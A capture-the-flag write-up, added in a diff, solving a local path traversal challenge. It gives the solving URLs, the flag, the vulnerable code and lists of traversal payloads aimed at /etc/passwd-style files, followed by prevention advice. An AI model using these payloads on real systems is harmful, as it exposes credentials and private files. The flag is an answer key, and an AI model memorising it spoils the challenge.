@@ -1,0 +1,202 @@
+# Weasel Path Escape - Writeup
+
+## Challenge Overview
+A file viewer application that doesn't properly validate file paths, making it vulnerable to path traversal attacks.
+
+## Vulnerability
+Path traversal (directory traversal) - allows reading files outside the intended directory using ../ sequences.
+
+## Solution
+
+### Step 1: Understand Normal Functionality
+Visit http://localhost:3402
+
+The application shows three public files:
+- welcome.txt
+- about.txt
+- terms.txt
+
+### Step 2: Test Path Traversal
+Try to access files outside the /public directory using ../
+
+Examples:
+```
+http://localhost:3402/view?file=../config.txt
+http://localhost:3402/view?file=../../secrets.txt
+http://localhost:3402/view?file=../../../flag.txt
+```
+
+### Step 3: Find the Flag
+The flag is located at: `../../../flag.txt`
+
+Access it via:
+```
+http://localhost:3402/view?file=../../../flag.txt
+```
+
+Or use the browser interface and enter:
+```
+../../../flag.txt
+```
+
+## Flag
+```
+42BCN{path_traversal_escapes_constraints}
+```
+
+## Technical Explanation
+
+### Vulnerable Code Pattern
+```python
+filename = request.args.get("file")
+# No validation!
+content = open(f"/public/{filename}").read()
+```
+
+### How Path Traversal Works
+
+Directory structure:
+```
+/
+├── app/
+│   ├── public/
+│   │   ├── welcome.txt
+│   │   ├── about.txt
+│   │   └── terms.txt
+│   └── flag.txt
+```
+
+Normal request:
+```
+file=welcome.txt → /public/welcome.txt ✓
+```
+
+Path traversal:
+```
+file=../flag.txt → /public/../flag.txt → /flag.txt ✓
+```
+
+The `../` sequence navigates up one directory level, escaping the /public folder.
+
+## Common Payloads
+
+### Basic Traversal
+```
+../file.txt
+../../file.txt
+../../../file.txt
+```
+
+### URL Encoding
+```
+..%2Ffile.txt
+..%252Ffile.txt (double encoding)
+```
+
+### Null Byte (older systems)
+```
+../../../etc/passwd%00.txt
+```
+
+### Windows
+```
+..\file.txt
+..\..\file.txt
+```
+
+### Mixed
+```
+..\/..\/file.txt
+```
+
+## Real-World Impact
+
+Path traversal can expose:
+- `/etc/passwd` - System user information
+- `/etc/shadow` - Password hashes
+- `C:\Windows\System32\config\SAM` - Windows credentials
+- Application source code
+- Configuration files with credentials
+- Database connection strings
+- API keys and secrets
+- Other users' files
+
+## Prevention
+
+### Method 1: Whitelist
+```python
+ALLOWED_FILES = ["welcome.txt", "about.txt", "terms.txt"]
+
+if filename not in ALLOWED_FILES:
+    return "Access denied"
+```
+
+### Method 2: Path Normalization
+```python
+from pathlib import Path
+
+base_dir = Path("/app/public")
+requested_file = (base_dir / filename).resolve()
+
+if not requested_file.is_relative_to(base_dir):
+    return "Access denied"
+```
+
+### Method 3: Remove Dangerous Characters
+```python
+import os
+
+# Remove path traversal sequences
+filename = filename.replace("../", "").replace("..\\", "")
+# Better: use os.path.basename to get only the filename
+filename = os.path.basename(filename)
+```
+
+### Method 4: Use File IDs
+```python
+# Map IDs to files instead of accepting filenames
+FILE_MAP = {
+    "1": "welcome.txt",
+    "2": "about.txt",
+    "3": "terms.txt"
+}
+
+file_id = request.args.get("id")
+filename = FILE_MAP.get(file_id)
+```
+
+## Testing for Path Traversal
+
+### Manual Testing
+1. Try ../ in filename parameters
+2. Test with URL encoding
+3. Try multiple levels (../../../)
+4. Test both / and \ slashes
+5. Look for error messages revealing paths
+
+### Automated Tools
+- Burp Suite (Intruder)
+- OWASP ZAP
+- Nikto
+- Custom scripts
+
+### Fuzzing Wordlist
+```
+../
+../../
+../../../
+..%2F
+..%252F
+....//
+..;/
+```
+
+## Defense in Depth
+
+1. **Input validation** - Whitelist allowed files
+2. **Path normalization** - Resolve absolute paths
+3. **Least privilege** - Run app with minimal permissions
+4. **File system isolation** - Chroot/containers
+5. **Web Application Firewall** - Block traversal patterns
+6. **Logging** - Monitor for suspicious patterns
+7. **Code review** - Audit file handling code
